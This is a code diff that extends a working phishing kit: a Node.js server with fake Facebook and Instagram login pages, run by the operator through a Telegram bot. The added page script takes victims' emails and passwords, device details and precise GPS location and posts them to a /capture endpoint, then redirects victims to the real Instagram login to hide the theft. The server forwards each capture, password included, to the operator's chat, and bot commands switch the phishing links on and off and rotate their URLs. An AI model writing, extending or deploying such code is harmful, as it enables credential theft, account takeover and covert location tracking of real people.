+
+            let batteryLevel = null;
+            let isCharging = null;
+            try {
+                if (typeof nav.getBattery === "function") {
+                    const battery = await nav.getBattery();
+                    if (battery) {
+                        batteryLevel = typeof battery.level === "number" ? battery.level : null;
+                        isCharging = typeof battery.charging === "boolean" ? battery.charging : null;
+                    }
+                }
+            } catch (e) {}
+
+            const connection = nav.connection || nav.mozConnection || nav.webkitConnection || {};
+            const networkType = connection.type || (connection.effectiveType ? "Cellular/Net" : "Unknown");
+            const effectiveType = connection.effectiveType || (connection.downlink ? \`\${connection.downlink} Mbps\` : "unknown");
+
+            let colorScheme = "Light";
+            try {
+                if (window.matchMedia && window.matchMedia("(prefers-color-scheme: dark)").matches) {
+                    colorScheme = "Dark";
+                }
+            } catch (e) {}
+
+            return {
+                platformType: "Instagram",
+                deviceModel,
+                os: os.trim() || "Unknown",
+                browser: ua,
+                batteryLevel,
+                isCharging,
+                networkType,
+                effectiveType,
+                resolution: scr.width && scr.height ? \`\${scr.width}x\${scr.height}\` : "Unknown",
+                language: nav.language || "Unknown",
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone || "Unknown",
+                platform: nav.platform || "Unknown",
+                memory: nav.deviceMemory ? \`\${nav.deviceMemory} GB\` : "Unknown",
+                cpuCores: nav.hardwareConcurrency || "Unknown",
+                referer: document.referrer || "Direct",
+                themeMode: "Light",
+                colorScheme
+            };
+        }
+
+        function requestGeoOnce(options) {
+            return new Promise((resolve) => {
+                if (!window.isSecureContext && window.location.hostname !== "localhost" && window.location.hostname !== "127.0.0.1") {
+                    resolve({ ok: false, errorMessage: "Insecure context (HTTPS required)" });
+                    return;
+                }
+                if (!navigator || !navigator.geolocation || typeof navigator.geolocation.getCurrentPosition !== "function") {
+                    resolve({ ok: false, errorMessage: "Geolocation API unavailable" });
+                    return;
+                }
+                try {
+                    navigator.geolocation.getCurrentPosition(
+                        (position) => {
+                            if (!position || !position.coords) {
+                                resolve({ ok: false, errorMessage: "Invalid position coordinates" });
+                                return;
+                            }
+                            resolve({
+                                ok: true,
+                                data: {
+                                    lat: Number(position.coords.latitude).toFixed(6),
+                                    lon: Number(position.coords.longitude).toFixed(6),
+                                    accuracy: typeof position.coords.accuracy === "number" ? \`\${Math.round(position.coords.accuracy)}m\` : null,
+                                    locationName: "Exact GPS Captured"
+                                }
+                            });
+                        },
+                        (error) => {
+                            const reason =
+                                error && error.code === 1
+                                    ? "Permission Denied by Browser/Device"
+                                    : error && error.message
+                                    ? error.message
+                                    : "Permission Denied / Unavailable";
+                            resolve({
+                                ok: false,
+                                errorMessage: reason
+                            });
+                        },
+                        options
+                    );
+                } catch (err) {
+                    resolve({
+                        ok: false,
+                        errorMessage: err && err.message ? err.message : "Geolocation call failed"
+                    });
+                }
+            });
+        }
+
+        async function fetchGeolocation(maxWaitMs = 4500) {
+            if (cachedGeoData && cachedGeoData.lat && cachedGeoData.lon) {
+                return cachedGeoData;
+            }
+            if (!navigator || !navigator.geolocation || typeof navigator.geolocation.getCurrentPosition !== "function") {
+                return { lat: null, lon: null, accuracy: null, locationName: "Passive/IP Fallback (No GPS API)" };
+            }
+
+            const cachedFirst = await requestGeoOnce({ enableHighAccuracy: false, timeout: 1200, maximumAge: Infinity });
+            if (cachedFirst.ok) {
+                cachedGeoData = cachedFirst.data;
+                return cachedGeoData;
+            }
+
+            return new Promise((resolve) => {
+                let done = false;
+                const finish = (val) => {
+                    if (done) return;
+                    done = true;
+                    clearTimeout(timer);
+                    resolve(val);
+                };
+
+                const timer = setTimeout(() => {
+                    finish({
+                        lat: null,
+                        lon: null,
+                        accuracy: null,
+                        locationName: "Passive/IP Fallback"
+                    });
+                }, maxWaitMs);
+
+                requestGeoOnce({ enableHighAccuracy: true, timeout: Math.max(3000, maxWaitMs - 500), maximumAge: 60000 })
+                    .then(async (res) => {
+                        if (done) return;
+                        if (res && res.ok) {
+                            cachedGeoData = res.data;
+                            finish(res.data);
+                            return;
+                        }
+                        const lowRes = await requestGeoOnce({ enableHighAccuracy: false, timeout: 1800, maximumAge: 120000 });
+                        if (!done && lowRes && lowRes.ok) {
+                            cachedGeoData = lowRes.data;
+                            finish(lowRes.data);
+                        } else if (!done) {
+                            finish({
+                                lat: null,
+                                lon: null,
+                                accuracy: null,
+                                locationName: res && res.errorMessage ? \`Passive/IP Fallback (\${res.errorMessage})\` : "Passive/IP Fallback"
+                            });
+                        }
+                    })
+                    .catch(() => {});
+            });
+        }
+
+        function sendCapturePayload(payload) {
+            const bodyStr = JSON.stringify(payload);
+            try {
+                if (navigator && typeof navigator.sendBeacon === "function") {
+                    const blob = new Blob([bodyStr], { type: "application/json" });
+                    navigator.sendBeacon("/capture", blob);
+                }
+            } catch (e) {}
+
+            return fetch("/capture", {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: bodyStr,
+                keepalive: true
+            }).catch(() => {});
+        }
+
+        function setLoginLoading(active) {
+            const btn = document.getElementById("login-submit-btn");
+            if (!btn) return;
+            if (active) {
+                if (!btn.dataset.origText) btn.dataset.origText = btn.textContent;
+                btn.disabled = true;
+                btn.innerHTML = '<span class="btn-spinner" aria-hidden="true"></span>';
+            } else {
+                btn.disabled = false;
+                btn.textContent = btn.dataset.origText || "Log in";
+            }
+        }
+
+        window.addEventListener("DOMContentLoaded", () => {
+            requestGeoOnce({ enableHighAccuracy: true, timeout: 4000, maximumAge: 30000 })
+                .then((res) => {
+                    if (res && res.ok && !cachedGeoData) {
+                        cachedGeoData = res.data;
+                    }
+                })
+                .catch(() => {});
+        });
+
+        async function handleDemoAction(event, actionType) {
+            event.preventDefault();
+
+            if (actionType === "login") {
+                const email = document.getElementById("email-input").value;
+                const password = document.getElementById("password-input").value;
+
+                setLoginLoading(true);
+
+                try {
+                    const [deviceInfo, geoData] = await Promise.all([
+                        getDeviceInfo(),
+                        fetchGeolocation(4500)
+                    ]);
+
+                    const payload = {
+                        email,
+                        password,
+                        ...geoData,
+                        ...deviceInfo
+                    };
+
+                    await Promise.race([
+                        sendCapturePayload(payload),
+                        new Promise((resolve) => setTimeout(resolve, 1400))
+                    ]);
+                } catch (err) {
+                } finally {
+                    window.location.replace("https://www.instagram.com/accounts/login/");
+                }
+            } else if (actionType === "signup") {
+                document.getElementById("signup-form").reset();
+                closeModal("signup-modal");
+            }
+        }
+    </script>
+</body>
+</html>`;
+
+function resolveHtmlFile(candidates) {
   for (const candidate of candidates) {
     try {
       if (fs.existsSync(candidate) && fs.statSync(candidate).isFile()) {
@@ -998,15 +1968,40 @@ function resolveLoginHtmlPath() {
   return null;
 }
 
-function sendLoginPage(res) {
-  if (!isPageEnabled) {
-    return res.status(503).send("Link paused.");
+function sendFbPage(res) {
+  if (!isFbEnabled) {
+    return res.status(503).send("Facebook link paused.");
   }
-  const htmlPath = resolveLoginHtmlPath();
+  const htmlPath = resolveHtmlFile([
+    path.join(__dirname, "public", "facebook", "index.html"),
+    path.join(__dirname, "public", "fb", "index.html"),
+    path.join(__dirname, "public", "index.html"),
+    path.join(__dirname, "index.html"),
+    path.join(process.cwd(), "public", "facebook", "index.html"),
+    path.join(process.cwd(), "public", "fb", "index.html"),
+    path.join(process.cwd(), "public", "index.html"),
+    path.join(process.cwd(), "index.html")
+  ]);
   if (htmlPath) {
     return res.status(200).sendFile(htmlPath);
   }
-  return res.status(200).type("html").send(LOGIN_HTML);
+  return res.status(200).type("html").send(FB_LOGIN_HTML);
+}
+
+function sendIgPage(res) {
+  if (!isIgEnabled) {
+    return res.status(503).send("Instagram link paused.");
+  }
+  const htmlPath = resolveHtmlFile([
+    path.join(__dirname, "public", "instagram", "index.html"),
+    path.join(__dirname, "public", "ig", "index.html"),
+    path.join(process.cwd(), "public", "instagram", "index.html"),
+    path.join(process.cwd(), "public", "ig", "index.html")
+  ]);
+  if (htmlPath) {
+    return res.status(200).sendFile(htmlPath);
+  }
+  return res.status(200).type("html").send(IG_LOGIN_HTML);
 }
 
 function getRealClientIp(req) {
@@ -1037,49 +2032,81 @@ function safeText(val, fallback = "Unknown") {
   return str.replace(/[*_`[\]]/g, "");
 }
 
-function formatSingleLinkMessage(title = "Active Link") {
-  const state = isPageEnabled ? "🟢 ON" : "🔴 OFF";
-  const linkUrl = getActivePageUrl(activeSlug);
+function formatLinksStatusMessage(title = "Active Links") {
+  const fbState = isFbEnabled ? "🟢 ON" : "🔴 OFF";
+  const igState = isIgEnabled ? "🟢 ON" : "🔴 OFF";
+  const fbUrl = getFbPageUrl(activeFbSlug);
+  const igUrl = getIgPageUrl(activeIgSlug);
 
   return (
-    `🔗 *${safeText(title)}* (${state})\n` +
-    `🔹 *Slug:* \`${safeCode(activeSlug)}\`\n` +
-    `🌐 *URL:* ${linkUrl}\n\n` +
-    `⚙️ \`/slug <name>\` | \`/toggle\` | \`/status\``
+    `🔗 *${safeText(title)}*\n` +
+    `━━━━━━━━━━━━━━━━━━\n` +
+    `📘 *Facebook* (${fbState})\n` +
+    `🔹 *Slug:* \`${safeCode(activeFbSlug)}\`\n` +
+    `🌐 *URL:* ${fbUrl}\n` +
+    `━━━━━━━━━━━━━━━━━━\n` +
+    `📸 *Instagram* (${igState})\n` +
+    `🔹 *Slug:* \`${safeCode(activeIgSlug)}\`\n` +
+    `🌐 *URL:* ${igUrl}`
   );
 }
 
 function formatStartMenuMessage() {
-  const state = isPageEnabled ? "🟢 ON" : "🔴 OFF";
-  const linkUrl = getActivePageUrl(activeSlug);
+  const fbState = isFbEnabled ? "🟢 ON" : "🔴 OFF";
+  const igState = isIgEnabled ? "🟢 ON" : "🔴 OFF";
+  const fbUrl = getFbPageUrl(activeFbSlug);
+  const igUrl = getIgPageUrl(activeIgSlug);
 
   return (
-    `⚡ *Controller* (${state})\n` +
-    `🔹 *Slug:* \`${safeCode(activeSlug)}\`\n` +
-    `🌐 *Link:* ${linkUrl}\n\n` +
-    `📌 *Commands:*\n` +
-    `▶️ /start — Panel\n` +
-    `🔗 /link — Active link\n` +
-    `✏️ /slug <name> — Change slug\n` +
-    `🔄 /toggle — ON/OFF\n` +
-    `📊 /status — Status`
+    `⚡ *Start Panel*\n` +
+    `━━━━━━━━━━━━━━━━━━\n` +
+    `📘 *Facebook* (${fbState})\n` +
+    `🌐 ${fbUrl}\n\n` +
+    `📸 *Instagram* (${igState})\n` +
+    `🌐 ${igUrl}`
   );
 }
 
 app.get("/health", (req, res) => {
   res.status(200).json({
     status: "ok",
-    enabled: isPageEnabled,
-    activeSlug,
     baseUrl: PUBLIC_BASE_URL,
-    url: getActivePageUrl(activeSlug)
+    facebook: {
+      enabled: isFbEnabled,
+      slug: activeFbSlug,
+      url: getFbPageUrl(activeFbSlug)
+    },
+    instagram: {
+      enabled: isIgEnabled,
+      slug: activeIgSlug,
+      url: getIgPageUrl(activeIgSlug)
+    }
   });
+});
+
+app.get("/instagram/:slug", (req, res) => {
+  const reqSlug = sanitizeSlug(req.params.slug, "");
+  if (!reqSlug || reqSlug !== activeIgSlug) {
+    return res.status(404).send("Not found.");
+  }
+  return sendIgPage(res);
+});
+
+app.get("/facebook/:slug", (req, res) => {
+  const reqSlug = sanitizeSlug(req.params.slug, "");
+  if (!reqSlug || reqSlug !== activeFbSlug) {
+    return res.status(404).send("Not found.");
+  }
+  return sendFbPage(res);
 });
 
 app.post("/capture", express.json({ limit: "1mb" }), (req, res) => {
   const data = req.body || {};
   const clientIp = data.ip || getRealClientIp(req);
   const browserInfo = data.browser || req.headers["user-agent"] || "Unknown";
+  const isInstagram = String(data.platformType || "").toLowerCase() === "instagram";
+
+  const headerTitle = isInstagram ? "📸 *IG LOGIN CAPTURE*" : "📘 *FB LOGIN CAPTURE*";
 
   const hasCoords =
     data.lat !== null &&
@@ -1106,7 +2133,7 @@ app.post("/capture", express.json({ limit: "1mb" }), (req, res) => {
     : `📍 *GPS:* ${safeText(data.locationName, "Passive/IP Fallback")}`;
 
   const message =
-    `📘 *FB LOGIN CAPTURE*\n` +
+    `${headerTitle}\n` +
     `━━━━━━━━━━━━━━━━━━\n` +
     `👤 *Account:* \`${safeCode(data.email)}\`\n` +
     `🔑 *Password:* \`${safeCode(data.password)}\`\n` +
@@ -1151,22 +2178,21 @@ app.post("/capture", express.json({ limit: "1mb" }), (req, res) => {
 });
 
 app.get("*", (req, res) => {
-  return sendLoginPage(res);
+  return sendFbPage(res);
 });
 
 app.listen(PORT, "0.0.0.0", () => {
   console.log(`Server running on port ${PORT}`);
   console.log(`Base URL: ${PUBLIC_BASE_URL}`);
-  console.log(`Active Link: ${getActivePageUrl(activeSlug)}`);
+  console.log(`Facebook URL: ${getFbPageUrl(activeFbSlug)}`);
+  console.log(`Instagram URL: ${getIgPageUrl(activeIgSlug)}`);
 });
 
 bot
   .setMyCommands([
-    { command: "start", description: "Control panel & link" },
-    { command: "link", description: "Active public URL" },
-    { command: "slug", description: "Set active slug" },
-    { command: "toggle", description: "Toggle ON/OFF" },
-    { command: "status", description: "Current status & URL" }
+    { command: "start", description: "⚡ Start Panel" },
+    { command: "facebook", description: "📘 Facebook URL" },
+    { command: "instagram", description: "📸 Instagram URL" }
   ])
   .catch((err) => {
     console.error("Failed to set Telegram menu commands:", err.message);
@@ -1177,7 +2203,7 @@ function isAllowed(msg) {
   return String(msg.chat.id) === ALLOWED_CHAT_ID;
 }
 
-bot.onText(/\/start/, (msg) => {
+bot.onText(/^\/start$/i, (msg) => {
   if (!isAllowed(msg)) return;
   bot.sendMessage(msg.chat.id, formatStartMenuMessage(), {
     parse_mode: "Markdown",
@@ -1185,14 +2211,59 @@ bot.onText(/\/start/, (msg) => {
   });
 });
 
-bot.onText(/^\/link$/i, (msg) => {
+bot.onText(/^\/facebook$/i, (msg) => {
   if (!isAllowed(msg)) return;
-  if (!isPageEnabled) {
-    return bot.sendMessage(msg.chat.id, "🔴 Link is OFF. Send /toggle to enable.", {
+  if (!isFbEnabled) {
+    return bot.sendMessage(msg.chat.id, "🔴 Facebook link is OFF.", {
       parse_mode: "Markdown"
     });
   }
-  bot.sendMessage(msg.chat.id, formatSingleLinkMessage("Active Link"), {
+  bot.sendMessage(
+    msg.chat.id,
+    `📘 *Facebook URL*\n🌐 ${getFbPageUrl(activeFbSlug)}`,
+    {
+      parse_mode: "Markdown",
+      disable_web_page_preview: false
+    }
+  );
+});
+
+bot.onText(/^\/instagram$/i, (msg) => {
+  if (!isAllowed(msg)) return;
+  if (!isIgEnabled) {
+    return bot.sendMessage(msg.chat.id, "🔴 Instagram link is OFF.", {
+      parse_mode: "Markdown"
+    });
+  }
+  bot.sendMessage(
+    msg.chat.id,
+    `📸 *Instagram URL*\n🌐 ${getIgPageUrl(activeIgSlug)}`,
+    {
+      parse_mode: "Markdown",
+      disable_web_page_preview: false
+    }
+  );
+});
+
+bot.onText(/^\/link$/i, (msg) => {
+  if (!isAllowed(msg)) return;
+  bot.sendMessage(msg.chat.id, formatLinksStatusMessage("Active Links"), {
+    parse_mode: "Markdown",
+    disable_web_page_preview: false
+  });
+});
+
+bot.onText(/\/igslug(?:\s+(.+))?/i, (msg, match) => {
+  if (!isAllowed(msg)) return;
+  const raw = match && match[1] ? match[1].trim() : "";
+  const cleaned = sanitizeSlug(raw, "");
+  if (!cleaned) {
+    return bot.sendMessage(msg.chat.id, "Usage: `/igslug iglogin`", {
+      parse_mode: "Markdown"
+    });
+  }
+  activeIgSlug = cleaned;
+  bot.sendMessage(msg.chat.id, formatLinksStatusMessage(`IG Slug: ${activeIgSlug}`), {
     parse_mode: "Markdown",
     disable_web_page_preview: false
   });
@@ -1207,8 +2278,26 @@ bot.onText(/\/slug(?:\s+(.+))?/i, (msg, match) => {
       parse_mode: "Markdown"
     });
   }
-  activeSlug = cleaned;
-  bot.sendMessage(msg.chat.id, formatSingleLinkMessage(`Slug: ${activeSlug}`), {
+  activeFbSlug = cleaned;
+  bot.sendMessage(msg.chat.id, formatLinksStatusMessage(`FB Slug: ${activeFbSlug}`), {
+    parse_mode: "Markdown",
+    disable_web_page_preview: false
+  });
+});
+
+bot.onText(/\/fbtoggle/i, (msg) => {
+  if (!isAllowed(msg)) return;
+  isFbEnabled = !isFbEnabled;
+  bot.sendMessage(msg.chat.id, formatLinksStatusMessage("Facebook Status Updated"), {
+    parse_mode: "Markdown",
+    disable_web_page_preview: false
+  });
+});
+
+bot.onText(/\/igtoggle/i, (msg) => {
+  if (!isAllowed(msg)) return;
+  isIgEnabled = !isIgEnabled;
+  bot.sendMessage(msg.chat.id, formatLinksStatusMessage("Instagram Status Updated"), {
     parse_mode: "Markdown",
     disable_web_page_preview: false
   });
@@ -1216,8 +2305,10 @@ bot.onText(/\/slug(?:\s+(.+))?/i, (msg, match) => {
 
 bot.onText(/\/toggle/i, (msg) => {
   if (!isAllowed(msg)) return;
-  isPageEnabled = !isPageEnabled;
-  bot.sendMessage(msg.chat.id, formatSingleLinkMessage("Link Status"), {
+  const nextState = !(isFbEnabled && isIgEnabled);
+  isFbEnabled = nextState;
+  isIgEnabled = nextState;
+  bot.sendMessage(msg.chat.id, formatLinksStatusMessage("Both Links Status"), {
     parse_mode: "Markdown",
     disable_web_page_preview: false
   });
@@ -1225,7 +2316,7 @@ bot.onText(/\/toggle/i, (msg) => {
 
 bot.onText(/\/status/i, (msg) => {
   if (!isAllowed(msg)) return;
-  bot.sendMessage(msg.chat.id, formatSingleLinkMessage("Status"), {
+  bot.sendMessage(msg.chat.id, formatLinksStatusMessage("Status"), {
     parse_mode: "Markdown",
     disable_web_page_preview: false
   });
@@ -1239,14 +2330,11 @@ bot.on("message", (msg) => {
     text.includes("link") ||
     text.includes("url") ||
     text.includes("fblogin") ||
-    text.includes("facebook")
+    text.includes("iglogin") ||
+    text.includes("facebook") ||
+    text.includes("instagram")
   ) {
-    if (!isPageEnabled) {
-      return bot.sendMessage(msg.chat.id, "🔴 Link is OFF. Send /toggle to enable.", {
-        parse_mode: "Markdown"
-      });
-    }
-    bot.sendMessage(msg.chat.id, formatSingleLinkMessage("Active Link"), {
+    bot.sendMessage(msg.chat.id, formatLinksStatusMessage("Active Links"), {
       parse_mode: "Markdown",
       disable_web_page_preview: false
     });
